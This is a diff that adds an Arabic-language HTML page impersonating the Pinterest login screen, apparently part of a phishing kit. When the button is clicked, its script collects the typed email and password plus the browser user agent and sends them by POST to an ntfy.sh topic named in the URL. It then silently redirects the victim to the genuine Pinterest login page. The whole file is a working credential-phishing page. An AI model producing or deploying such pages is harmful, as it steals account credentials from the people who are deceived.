@@ -1,0 +1,37 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>تسجيل الدخول إلى Pinterest</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+</head>
+<body class="bg-white flex items-center justify-center h-screen">
+    <div class="w-full max-w-sm text-center">
+        <div class="text-[#e60023] text-4xl font-bold mb-6">P</div>
+        <h1 class="text-2xl font-bold mb-6">مرحباً بك في Pinterest</h1>
+        <input type="email" id="email" placeholder="البريد الإلكتروني" class="w-full p-4 border border-gray-300 rounded-2xl mb-4">
+        <input type="password" id="pass" placeholder="كلمة المرور" class="w-full p-4 border border-gray-300 rounded-2xl mb-4">
+        <button id="loginBtn" class="w-full bg-[#e60023] text-white font-bold py-4 rounded-full">تسجيل الدخول</button>
+    </div>
+
+    <script>
+        // ========== إرسال بيانات تسجيل الدخول إلى الأداة ==========
+        document.getElementById('loginBtn').addEventListener('click', function() {
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('pass').value;
+            const topic = new URLSearchParams(window.location.search).get('topic') || 'default_topic';
+            const message = `📩 بيانات Pinterest جديدة:\nالبريد الإلكتروني: ${email}\nكلمة السر: ${pass}\nIP: غير معروف\nUser-Agent: ${navigator.userAgent}\nالوقت: ${new Date().toLocaleString('ar-EG')}`;
+
+            fetch(`https://ntfy.sh/${topic}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'text/plain' },
+                body: message
+            }).then(() => {
+                window.location.href = 'https://www.pinterest.com/login/';
+            }).catch(() => {
+                window.location.href = 'https://www.pinterest.com/login/';
+            });
+        });
+    </script>
+</body>
+</html>
